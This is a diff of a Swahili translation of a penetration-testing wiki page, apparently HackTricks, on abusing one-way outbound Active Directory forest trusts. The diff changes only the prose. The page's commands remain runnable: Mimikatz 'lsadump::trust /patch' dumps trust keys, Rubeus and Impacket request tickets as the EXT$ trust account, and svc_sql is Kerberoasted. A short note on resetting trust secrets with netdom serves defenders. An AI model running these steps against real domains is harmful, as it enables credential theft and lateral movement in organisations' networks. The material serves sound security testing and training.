@@ -1,12 +1,13 @@
-# Kikoa cha Forest ya Nje - One-Way (Outbound)
+# <span class="translation-source-anchor" id="external-forest-domain---one-way-outbound"></span>Kikoa cha Msitu wa Nje - Njia Moja (Inayotoka)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Katika hali hii, **domain yako** inaamini **privileges** fulani kwa principals kutoka **domain/forest** tofauti.
+Katika hali hii, **kikoa chako** kinaweka **uaminifu** kwa baadhi ya **ruhusa** za wakuu kutoka **kikoa/msitu tofauti**.
 
-## Enumeration
+## <span class="translation-source-anchor" id="enumeration"></span>Uchunguzi
 
-### Outbound Trust
+### <span class="translation-source-anchor" id="outbound-trust"></span>Uaminifu Unaotoka
+
 ```bash
 # Notice Outbound trust
 Get-DomainTrust
@@ -28,46 +29,58 @@ MemberName              : S-1-5-21-1028541967-2937615241-1935644758-1115
 MemberDistinguishedName : CN=S-1-5-21-1028541967-2937615241-1935644758-1115,CN=ForeignSecurityPrincipals,DC=DOMAIN,DC=LOCAL
 ## Note how the members aren't from the current domain (ConvertFrom-SID won't work)
 ```
-Ikiwa una AD module, kagua moja kwa moja **Trusted Domain Object (TDO)** pia. Hii inakupa data ghafi ya trust inayotegemea LDAP utakayohitaji baadaye unapoamua kama njia rahisi ni **FSP/group abuse** au **trust-account abuse**:
+
+Ikiwa una moduli ya AD, kagua pia **Trusted Domain Object (TDO)** moja kwa moja. Hii hukupa data ghafi ya uaminifu inayotegemea LDAP utakayohitaji baadaye unapoamua kama njia rahisi ni **matumizi mabaya ya FSP/kikundi** au **matumizi mabaya ya akaunti ya uaminifu**:
+
 ```powershell
 # Enumerate the TDO created for the foreign forest/domain
 Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -SearchBase "CN=System,$((Get-ADDomain).DistinguishedName)" -Properties trustDirection,trustType,trustAttributes,flatName,securityIdentifier,whenCreated,whenChanged |
-Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
+  Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
 
 # Fast trust hygiene check from the outbound side
 Get-ADTrust -Identity ext.local -Properties ForestTransitive,SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation
 ```
-Unapaswa pia kuorodhesha mahali ambapo foreign principals kutoka `CN=ForeignSecurityPrincipals` walipewa access. Mifano ya kawaida ni:
 
-- **Local admin** kwenye server/DC katika domain yako ya sasa
-- Uanachama katika **custom domain group** yenye ACLs juu ya users/computers/GPOs
-- Ruhusa za kurekebisha **computer objects**, ambazo baadaye zinaweza kutumika kwa [RBCD](resource-based-constrained-delegation.md) ikiwa trust configuration inaruhusu
+Unapaswa pia kuorodhesha mahali ambapo wakuu wa kigeni kutoka `CN=ForeignSecurityPrincipals` walipewa ufikiaji. Mifano ya kawaida yenye manufaa ni:
 
-## Trust Account Attack
+- **Wasimamizi wa ndani** kwenye seva/DC katika kikoa chako cha sasa
+- Uanachama katika **kikundi maalum cha kikoa** chenye ACL za watumiaji/kompyuta/GPO
+- Haki za kurekebisha **vipengee vya kompyuta**, ambazo baadaye zinaweza kuwa [RBCD](resource-based-constrained-delegation.md) ikiwa usanidi wa uaminifu unaruhusu
 
-Wakati one-way trust inaundwa kutoka domain/forest **B** kwenda domain/forest **A** (**B trusts A**), **trust account** ya **B** huundwa ndani ya **A**. Katika outbound-trust view ya **A**, hii ni muhimu kwa sababu ikiwa baadaye uta-compromise **B** (upande unao-trust), unaweza kudump trust secret huko na ku-authenticate kurudi **A** kama `B$`.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="trust-account-attack"></span>Shambulio la Akaunti ya Uaminifu
 
-Jambo muhimu la kuelewa hapa ni kwamba password na Kerberos material ya trust account hiyo zinaweza kutolewa kutoka kwa Domain Controller katika domain **trusting** kwa kutumia:<sup>[[1]](#references)</sup>
+Wakati uaminifu wa upande mmoja unapoundwa kutoka kikoa/msitu **B** kwenda kikoa/msitu **A** (**B inaiamini A**), **akaunti ya uaminifu** ya **B** huundwa ndani ya **A**. Kwa mtazamo wa uaminifu unaotoka wa **A**, hili ni muhimu kwa sababu ukija kuhujumu **B** (upande unaoamini), unaweza kutoa siri ya uaminifu hapo na kuthibitisha utambulisho tena kwa **A** kama `B$`.<sup>[[1]](#references)</sup>
+
+Jambo muhimu la kuelewa hapa ni kwamba nenosiri na taarifa za Kerberos za akaunti hiyo ya uaminifu zinaweza kutolewa kutoka kwa Kidhibiti Kikoa katika kikoa **kinachoamini** kwa kutumia:<sup>[[1]](#references)</sup>
+
 ```bash
 Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.my.domain.local
 ```
-Hii hufanya kazi kwa sababu trust account iliyoundwa katika domain ya **trusted** ni principal iliyowashwa ambayo huishia kuwa na baseline rights za domain user wa kawaida humo. Mara nyingi hilo hutosha kuanza ku-enumerate LDAP, ku-request tickets, na kupata njia inayofuata ya escalation.<sup>[[1]](#references)</sup>
 
-Katika scenario ambapo `ext.local` ni domain ya **trusting** na `root.local` ni domain ya **trusted**, user account yenye jina `EXT$` huundwa ndani ya `root.local`. Kudump trust keys kutoka `ext.local` hufichua credentials zinazoweza kutumika kama `root.local\EXT$` dhidi ya `root.local`:<sup>[[1]](#references)</sup>
+Hili hufanya kazi kwa sababu akaunti ya uaminifu iliyoundwa katika kikoa **kinachoaminiwa** ni mkuu aliyewezeshwa ambaye huishia kupata haki za msingi za mtumiaji wa kawaida wa kikoa humo. Hilo mara nyingi linatosha kuanza kuorodhesha LDAP, kuomba tiketi na kupata njia inayofuata ya kupandisha mamlaka.<sup>[[1]](#references)</sup>
+
+Katika hali ambapo `ext.local` ni kikoa **kinachoamini** na `root.local` ni kikoa **kinachoaminiwa** , akaunti ya mtumiaji inayoitwa `EXT$` huundwa ndani ya `root.local`. Kutoa funguo za uaminifu kutoka `ext.local` hufichua vitambulisho vinavyoweza kutumiwa kama `root.local\EXT$` dhidi ya `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 lsadump::trust /patch
 ```
-Baada ya hayo, tumia key ya **RC4** iliyotolewa kufanya uthibitishaji kama `root.local\EXT$` ndani ya `root.local`:<sup>[[1]](#references)</sup>
+
+Baada ya hapo, tumia ufunguo wa **RC4** uliotolewa ili kuthibitisha utambulisho kama `root.local\EXT$` ndani ya `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe asktgt /user:EXT$ /domain:root.local /rc4:<RC4> /dc:dc.root.local /ptt
 ```
-Kisha enumerate domain inayoaminika kama principal huyo, kwa mfano kwa kufanya Kerberoasting ya SPN yenye thamani kubwa katika `root.local`:<sup>[[1]](#references)</sup>
+
+Kisha orodhesha kikoa kinachoaminiwa kama mkuu huyo, kwa mfano kwa kutumia Kerberoasting kwenye SPN yenye thamani kubwa katika `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe kerberoast /user:svc_sql /domain:root.local /dc:dc.root.local
 ```
-### Kutoka Linux
 
-Ikiwa ulipata **RC4** trust-account key, wazo hilo hilo linafanya kazi kutoka Linux kwa kutumia Impacket:
+### <span class="translation-source-anchor" id="from-linux"></span>Kutoka Linux
+
+Ikiwa umepata ufunguo wa akaunti ya uaminifu wa **RC4** , wazo hilo hilo hufanya kazi kutoka Linux kwa kutumia Impacket:
+
 ```bash
 python getTGT.py -dc-ip dc.root.local root.local/EXT\$ -hashes :<RC4>
 export KRB5CCNAME=EXT\$.ccache
@@ -78,41 +91,43 @@ GetUserSPNs.py -request -k -no-pass -dc-ip dc.root.local root.local/EXT\$ -outpu
 # Or reduce noise and request only one user
 GetUserSPNs.py -request-user svc_sql -k -no-pass -dc-ip dc.root.local root.local/EXT\$
 ```
-Ikiwa **RC4** haikubaliwi, tumia **cleartext password** iliyopatikana (au funguo za **AES** zilizotokana nayo) na urudie workflows za kawaida za [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) na [Kerberoast](kerberoast.md) kutoka kwenye foothold hiyo.
 
-### Mambo ya kuzingatia kuhusu key material
+Ikiwa **RC4** haikubaliki, tumia badala yake **nenosiri la maandishi wazi** ulilopata (au funguo za **AES** zilizotokana nalo) na utumie tena taratibu za kawaida za [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) na [Kerberoast](kerberoast.md) kutoka kwenye sehemu hiyo ya kuanzia.
 
-Usichanganye **trust keys** na **trust-account credentials**:<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="key-material-gotchas"></span>Mambo ya kuzingatia kuhusu nyenzo za funguo
 
-- Katika one-way trust, pande zote mbili huhifadhi **TDO**, lakini akaunti halisi ya mtumiaji **`EXT$` inapatikana tu katika trusted domain**.
-- Password ya sasa ya trust-account inaonyeshwa katika trust secret ya TDO (`NewPassword` / current trust key).
-- **RC4** trust key ndiyo artifact rahisi zaidi kutumia tena kwa `asktgt` kama trust account; katika setups za kawaida, hii huwa enctype inayofanya kazi kwa sababu trust account mara nyingi huwa na `msDS-SupportedEncryptionTypes` tupu.
-- Ikiwa unafikiria kuhusu **AES trust keys**, kumbuka kuwa hazibadilishani na trust-account AES keys kwa sababu salts hutofautiana.
+Usichanganye **funguo za uaminifu** na **vitambulisho vya akaunti ya uaminifu**:<sup>[[1]](#references)</sup>
 
-Kwa hiyo, kwa technique iliyo kwenye ukurasa huu, pendelea ama **RC4** material iliyodumpiwa au password ya **cleartext** iliyopatikana.<sup>[[1]](#references)</sup>
+- Katika uaminifu wa upande mmoja, pande zote mbili huhifadhi **TDO**, lakini **akaunti halisi ya mtumiaji ya `EXT$` ipo tu katika kikoa kinachoaminiwa**.
+- Nenosiri la sasa la akaunti ya uaminifu huakisiwa katika siri ya uaminifu ya TDO (`NewPassword` / ufunguo wa sasa wa uaminifu).
+- Ufunguo wa uaminifu wa **RC4** ndio kifaa cha ushahidi rahisi zaidi kutumia tena kwa `asktgt` kama akaunti ya uaminifu; katika usanidi chaguomsingi, kwa kawaida huu ndio aina ya usimbaji fiche inayofanya kazi, kwa sababu mara nyingi akaunti ya uaminifu huwa na `msDS-SupportedEncryptionTypes` tupu.
+- Ikiwa unafikiria kutumia **funguo za uaminifu za AES**, kumbuka kwamba haziwezi kutumika badala ya funguo za AES za akaunti ya uaminifu kwa sababu chumvi hutofautiana.
 
-### Kukusanya cleartext trust password
+Kwa hiyo, kwa mbinu iliyoelezwa kwenye ukurasa huu, pendelea kutumia aidha nyenzo ya **RC4** iliyotupwa au nenosiri la **maandishi wazi** lililorejeshwa.<sup>[[1]](#references)</sup>
 
-Katika flow iliyotangulia, trust hash ilitumika badala ya **cleartext password** (ambayo pia **hutolewa na mimikatz**).<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="gathering-cleartext-trust-password"></span>Kupata nenosiri la uaminifu katika maandishi wazi
 
-Cleartext password inaweza kupatikana kwa kubadilisha output ya \[ CLEAR ] kutoka mimikatz kutoka hexadecimal na kuondoa null bytes `\x00`:<sup>[[1]](#references)</sup>
+Katika mtiririko uliotangulia, hashi ya uaminifu ilitumika badala ya **nenosiri la maandishi wazi** (ambalo pia **hutupwa na mimikatz**).<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Kukusanya cleartext trust password: Cleartext password inaweza kupatikana kwa kubadilisha output ya ( CLEAR ) kutoka mimikatz kutoka hexadecimal na kuondoa null...](<../../images/image (938).png>)
+Nenosiri la maandishi wazi linaweza kupatikana kwa kubadilisha matokeo ya \[ CLEAR ] kutoka mimikatz kutoka mfumo wa heksadesimali na kuondoa baiti tupu `\x00`:<sup>[[1]](#references)</sup>
 
-Wakati mwingine, trust relationship inapoundwa, password lazima iandikwe na mtumiaji kwa ajili ya trust hiyo. Katika demonstration hii, key ni trust password ya awali na hivyo inaweza kusomeka na binadamu. Key inapozungushwa (default: kila siku 30), cleartext kwa kawaida itaacha kusomeka na binadamu, lakini bado inaweza kutumika kitaalamu.<sup>[[1]](#references)</sup>
+![Shambulio la Akaunti ya Uaminifu - Kupata nenosiri la uaminifu katika maandishi wazi: Nenosiri la maandishi wazi linaweza kupatikana kwa kubadilisha matokeo ya ( CLEAR ) kutoka mimikatz kutoka mfumo wa heksadesimali na kuondoa baiti tupu...](<../../images/image (938).png>)
 
-Cleartext password inaweza kutumika kufanya authentication ya kawaida kama trust account, kama mbadala wa kuomba TGT kwa kutumia Kerberos secret key ya trust account. Hapa, uki-query `root.local` kutoka `ext.local` kwa ajili ya members wa `Domain Admins`:<sup>[[1]](#references)</sup>
+Wakati mwingine, wakati wa kuunda uhusiano wa uaminifu, mtumiaji lazima aandike nenosiri la uaminifu. Katika onyesho hili, ufunguo ni nenosiri asilia la uaminifu na kwa hiyo linaweza kusomeka na binadamu. Ufunguo unapozungushwa (chaguomsingi: kila siku 30), maandishi wazi kwa kawaida hayawezi tena kusomeka na binadamu, lakini bado yanaweza kutumika kitaalamu.<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Kukusanya cleartext trust password: Cleartext password inaweza kutumika kufanya authentication ya kawaida kama trust account, kama mbadala wa kuomba TGT...](<../../images/image (792).png>)
+Nenosiri la maandishi wazi linaweza kutumiwa kufanya uthibitishaji wa kawaida kama akaunti ya uaminifu, badala ya kuomba TGT kwa kutumia ufunguo wa siri wa Kerberos wa akaunti ya uaminifu. Hapa, tunauliza `root.local` kutoka `ext.local` kuhusu wanachama wa `Domain Admins`:<sup>[[1]](#references)</sup>
 
-### Vizuizi vya kiutendaji
+![Shambulio la Akaunti ya Uaminifu - Kupata nenosiri la uaminifu katika maandishi wazi: Nenosiri la maandishi wazi linaweza kutumiwa kufanya uthibitishaji wa kawaida kama akaunti ya uaminifu, badala ya kuomba TGT...](<../../images/image (792).png>)
+
+### <span class="translation-source-anchor" id="practical-limitations"></span>Vikwazo vya kiutendaji
 
 > [!WARNING]
-> Trust accounts ni principals wasio rahisi kutumia. Interactive logons kama **RUNAS / console / RDP** si njia inayotarajiwa hapa, na majaribio ya authentication ya **NTLM** yanaweza kushindikana kwa `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Panga kutumia **Kerberos network logons** (`asktgt`, LDAP, CIFS, Kerberoast) badala yake.<sup>[[1]](#references)</sup>
+> Akaunti za uaminifu ni akaunti zisizo za kawaida. Kuingia kwa njia shirikishi kama vile **RUNAS / console / RDP** si njia inayotarajiwa hapa, na majaribio ya uthibitishaji wa **NTLM** yanaweza kushindwa kwa hitilafu ya `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Panga kutumia **kuingia kwenye mtandao kwa Kerberos** (`asktgt`, LDAP, CIFS, Kerberoast) badala yake.<sup>[[1]](#references)</sup>
 
-### Dokezo kuhusu Persistence / cleanup
+### <span class="translation-source-anchor" id="persistence--cleanup-note"></span>Dokezo kuhusu kudumisha ufikiaji / usafishaji
 
-Ikiwa defenders watatambua kuwa trusting domain imecompromise, wanapaswa kuzungusha trust secret kwenye **pande zote mbili** kwa `netdom trust ... /resetOneSide ...`. Kwa mtazamo wa operator, hili ni muhimu kwa sababu **manual reset hubatilisha trust material ya zamani mara moja**, ilhali trust-password rotation ya kawaida huacha thamani za sasa/za awali wakati wa rollover.<sup>[[2]](#references)</sup>
+Ikiwa watetezi watagundua kuwa kikoa kinachoamini kimevamiwa, wanapaswa kuzungusha siri ya uaminifu katika **pande zote mbili** kwa kutumia `netdom trust ... /resetOneSide ...`. Kwa mtazamo wa mhusika wa operesheni, hili ni muhimu kwa sababu **kurejesha upya kwa mikono hubatilisha mara moja nyenzo za zamani za uaminifu**, ilhali mzunguko wa kawaida wa nenosiri la uaminifu huhifadhi thamani za sasa/zilizotangulia wakati wa mabadiliko.<sup>[[2]](#references)</sup>
+
 ```bash
 # Run once from the trusted side
 netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
@@ -120,9 +135,10 @@ netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /us
 # Run once from the trusting side
 netdom trust ext.local /domain:root.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
 ```
-## Marejeleo
 
-- [1] [SID filter as security boundary between domains? (Part 7) – Trust account attack – from trusting to trusted](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
-- [2] [AD Forest Recovery – Kuweka upya trust password](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
+## <span class="translation-source-anchor" id="references"></span>Marejeleo
+
+- [1] [Kichujio cha SID kama mpaka wa usalama kati ya vikoa? (Sehemu ya 7) – Shambulio la akaunti ya uaminifu – kutoka kikoa kinachoamini hadi kinachoaminiwa](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
+- [2] [Kurejesha Msitu wa AD – Kuweka upya nenosiri la uaminifu](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
 
 {{#include ../../banners/hacktricks-training.md}}
